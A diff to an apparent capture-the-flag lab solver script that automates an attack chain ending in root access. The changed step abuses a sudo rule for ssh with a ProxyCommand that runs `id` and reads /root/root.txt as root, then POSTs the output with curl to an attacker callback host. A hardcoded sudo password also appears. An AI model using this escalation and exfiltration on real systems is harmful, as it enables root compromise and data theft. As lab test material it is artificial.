@@ -22,7 +22,7 @@ EXPECTED = {
     "root": os.environ["COZY_EXPECTED_ROOT_FLAG"],
 }
 received: dict[str, bytes] = {}
-received_events = {name: threading.Event() for name in ("identity", "jar", "db")}
+received_events = {name: threading.Event() for name in ("identity", "jar", "db", "root")}
 
 
 class NoRedirect(urllib.request.HTTPRedirectHandler):
@@ -184,13 +184,16 @@ def main():
     sudo = run_ssh(recovered, "printf '%s\\n' 'manchesterunited' | sudo -S -p '' -l")
     assert "/usr/bin/ssh *" in sudo.stdout, f"josh does not have the expected sudo SSH rule: {sudo.stdout!r}"
 
-    # ProxyCommand is executed by the sudo-authorized SSH client as root.
+    # ProxyCommand is executed locally by the SSH client as root. Send both
+    # the effective identity and Root Flag to the independent attacker callback.
     root_command = (
         "printf '%s\\n' 'manchesterunited' | sudo -S -p '' "
-        "/usr/bin/ssh -o ProxyCommand='cat /root/root.txt >&2' x"
+        "/usr/bin/ssh -o ProxyCommand='(id; cat /root/root.txt) | "
+        "curl -fsS -o /dev/null -X POST --data-binary @- http://cozy-attacker:8000/root' x"
     )
-    root = run_ssh(recovered, root_command)
-    root_output = root.stdout + root.stderr
+    run_ssh(recovered, root_command)
+    root_output = wait_for("root").decode("utf-8", "replace")
+    assert "uid=0(root)" in root_output, f"ProxyCommand did not execute as root: {root_output!r}"
     assert EXPECTED["root"] in root_output, f"ProxyCommand did not disclose the exact Root Flag: {root_output!r}"
 
     print("PASS: public Actuator -> kanderson session takeover -> protected Web Flag ->")
